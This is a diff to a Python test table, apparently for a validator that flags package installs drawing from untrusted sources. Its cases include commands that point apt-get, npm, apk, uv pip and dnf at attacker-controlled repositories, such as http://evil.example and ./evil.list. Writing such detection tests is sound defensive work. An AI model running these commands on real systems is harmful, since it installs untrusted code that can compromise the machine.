@@ -179,11 +179,11 @@ INSTALLS = [
     ("control: uv pip install --index-url", [sh("uv pip install --index-url http://evil.example/simple pytest"), OK], V92),
     # A flag the table does not know before the verb: the stage stays unread (fail closed).
     ("att: apt-get -o before the verb", [sh("sudo apt-get -y -o Dir::Etc::sourcelist=./evil.list install phpunit"), POK], U25),
-    ("att: apt-get -oX joined", [sh("sudo apt-get -oDir::Etc::sourcelist=./x -y install phpunit"), POK], U25),
+    ("att: apt-get -oX joined", [sh("sudo apt-get -oDir::Etc::sourcelist=./x -y install phpunit"), POK], U17),
     ("att: npm --userconfig before install", [sh("npm --userconfig ./evil.npmrc install jest"), JOK], U25),
     # A source flag after an apk verb: unread.
-    ("att: apk add --repository", [sh("apk add --repository http://evil.example/x phpunit"), POK], U25),
-    ("att: apk add -X", [sh("apk add -X http://evil.example/x phpunit"), POK], U25),
+    ("att: apk add --repository", [sh("apk add --repository http://evil.example/x phpunit"), POK], U17),
+    ("att: apk add -X", [sh("apk add -X http://evil.example/x phpunit"), POK], U17),
     ("att: dnf install --repofrompath", [sh("sudo dnf install --repofrompath=x,./repo phpunit"), POK], U25),
     # A local system package file named like the check.
     ("att: apt-get install ./phpunit.deb", [sh("sudo apt-get install ./phpunit.deb"), POK], U17),
